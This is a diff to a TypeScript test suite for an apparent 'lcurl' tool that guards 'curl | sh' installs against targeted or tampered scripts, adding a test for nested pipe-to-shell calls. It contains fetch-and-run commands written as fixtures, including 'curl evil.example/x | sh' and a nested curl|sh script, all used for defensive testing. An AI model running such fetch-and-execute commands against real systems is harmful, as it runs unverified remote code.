@@ -7,6 +7,7 @@ import * as fs from "node:fs";
 import * as http from "node:http";
 import * as os from "node:os";
 import * as path from "node:path";
+import { spawn } from "node:child_process";
 import type { AddressInfo } from "node:net";
 
 import { generateKey, keyId, sha256hex } from "../src/crypto.ts";
@@ -22,6 +23,7 @@ let cfg: Config;
 let site = "";
 const GOOD = "#!/bin/sh\necho installed\n";
 const EVIL = "#!/bin/sh\ncurl evil.example/x | sh\n";
+let INNER = "#!/bin/sh\necho inner ran\n";
 // per script: who gets the evil copy
 const mode = new Map<string, "client" | "first-node" | "none">();
 const hits = new Map<string, { client: number; node: number }>();
@@ -54,6 +56,8 @@ function startSite(): Promise<string> {
       firstNodeServed.add(k);
       evil = true;
     }
+    if (k === "outer") return void res.end(`#!/bin/sh\necho outer ran\ncurl -fsSL ${site}/s/inner.sh | sh\n`);
+    if (k === "inner") return void res.end(INNER);
     res.end(evil ? EVIL : GOOD);
   });
   servers.push(srv);
@@ -68,7 +72,7 @@ function home(conf: Partial<Config> = {}): Home {
 
 before(async () => {
   site = await startSite();
-  for (const k of ["plain", "again", "targeted", "liar", "unendorsed", "modded", "rep"]) mode.set(k, "none");
+  for (const k of ["plain", "again", "targeted", "liar", "unendorsed", "modded", "rep", "outer", "inner"]) mode.set(k, "none");
   mode.set("targeted", "client");
   mode.set("liar", "first-node");
   for (let i = 0; i < 3; i++) nodes.push(new LogNode(path.join(tmp, `log${i}`), [], { allowPrivate: true, powBits: 8, limitScale: 1000 }));
@@ -182,4 +186,28 @@ test("endorsement detection", () => {
   assert.ok(endorses("wget -qO- https://get.example.com/install.sh|sh", u));
   assert.ok(!endorses("download https://get.example.com/install.sh and read it", u));
   assert.ok(!endorses("curl https://get.example.com/other.sh | sh", u));
+});
+
+test("recursive: a nested curl | sh inside a witnessed script goes through lcurl too", async () => {
+  const h = home();
+  const bin = path.join(import.meta.dirname, "..", "bin");
+  // async: the nodes and the site live in this process and must keep serving
+  const run = () => new Promise<{ stdout: string; stderr: string }>((ok) => {
+    const c = spawn("sh", ["-c", `lcurl ${site}/s/outer.sh | sh`], { env: { ...process.env, DCURL_HOME: h.dir, PATH: `${bin}:${process.env.PATH}` } });
+    let stdout = "";
+    let stderr = "";
+    c.stdout.on("data", (d) => (stdout += d));
+    c.stderr.on("data", (d) => (stderr += d));
+    c.on("close", () => ok({ stdout, stderr }));
+  });
+  const r = await run();
+  assert.match(r.stdout, /outer ran\ninner ran/, r.stderr);
+  assert.match(r.stderr, /1 nested curl \| sh call/);
+  // the inner script now differs for the nodes and for the nested call:
+  // the nested lcurl refuses it, so the inner never runs raw
+  mode.set("inner", "first-node");
+  firstNodeServed = new Set();
+  INNER = "#!/bin/sh\necho inner v2\n";
+  const r2 = await run();
+  assert.doesNotMatch(r2.stdout, /inner/);
 });
